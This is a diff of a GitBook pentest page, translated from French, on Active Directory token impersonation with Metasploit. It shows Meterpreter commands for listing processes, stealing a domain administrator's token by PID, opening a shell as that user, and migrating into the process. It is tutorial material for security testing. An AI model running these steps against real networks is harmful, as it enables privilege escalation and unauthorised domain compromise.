@@ -1,10 +1,30 @@
 ---
-icon: key
+description: >-
+  Active Directory security notes for Token Impersonation, covering enumeration, Kerberos, credentials, ACL abuse, lateral movement, exploitation workflow, and validation steps.
+icon: right-left
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
 
-# Usurpation de jeton
+# Token Impersonation
 
-Pour cette partie, nous utilisons `Metasploit`.
+For this part, we use `Metasploit`.
 
 {% code overflow="wrap" %}
 ```bash
@@ -12,7 +32,7 @@ msfconsole
 ```
 {% endcode %}
 
-Nous partons du principe que nous avons déjà compromis le compte `user1`.
+We assume that we have already compromised the `user1` account.
 
 {% code overflow="wrap" %}
 ```bash
@@ -24,7 +44,7 @@ show options
 
 <figure><img src="../../.gitbook/assets/image (3319).png" alt=""><figcaption></figcaption></figure>
 
-Nous configurons ensuite le module avec les bons paramètres.
+We then configure the module with the correct parameters.
 
 {% code overflow="wrap" %}
 ```bash
@@ -43,7 +63,7 @@ shell
 
 <figure><img src="../../.gitbook/assets/image (3320).png" alt=""><figcaption></figcaption></figure>
 
-Depuis `Meterpreter`, nous listons les processus actifs sur la machine.
+From `Meterpreter`, we list the active processes on the machine.
 
 {% code overflow="wrap" %}
 ```bash
@@ -51,11 +71,11 @@ ps
 ```
 {% endcode %}
 
-Certains processus peuvent appartenir à un administrateur du domaine.
+Some processes may belong to a domain administrator.
 
 <figure><img src="../../.gitbook/assets/image (3321).png" alt=""><figcaption></figcaption></figure>
 
-Nous pouvons alors voler le jeton du processus ciblé à partir de son PID.
+We can then steal the targeted process's token from its PID.
 
 {% code overflow="wrap" %}
 ```bash
@@ -65,9 +85,9 @@ steal_token 6984
 
 <figure><img src="../../.gitbook/assets/image (3322).png" alt=""><figcaption></figcaption></figure>
 
-Ce jeton correspond à la session d’ouverture du compte administrateur.
+This token corresponds to the opening session of the administrator account.
 
-Si nous ouvrons maintenant une shell, elle s’exécute dans le contexte de cet utilisateur.
+If we now open a shell, it runs in the context of that user.
 
 {% code overflow="wrap" %}
 ```bash
@@ -77,9 +97,9 @@ shell
 
 <figure><img src="../../.gitbook/assets/image (3323).png" alt=""><figcaption></figcaption></figure>
 
-Autre possibilité : migrer notre charge dans ce processus pour hériter de son contexte.
+Another possibility: migrate our load into this process to inherit its context.
 
-Si besoin, nous pouvons d’abord revenir à notre contexte initial.
+If necessary, we can first return to our initial context.
 
 {% code overflow="wrap" %}
 ```bash
@@ -87,7 +107,7 @@ rev2self
 ```
 {% endcode %}
 
-Nous lançons ensuite la migration vers le PID ciblé.
+We then launch the migration to the targeted PID.
 
 {% code overflow="wrap" %}
 ```bash
@@ -97,7 +117,7 @@ migrate 6984
 
 <figure><img src="../../.gitbook/assets/image (3324).png" alt=""><figcaption></figcaption></figure>
 
-La limite reste simple : si le processus meurt, la session migrée tombe aussi.
+The limit remains simple: if the process dies, the migrated session also falls.
 
 > 172.16.0.10 - Meterpreter session 1 closed. Reason: Died
 
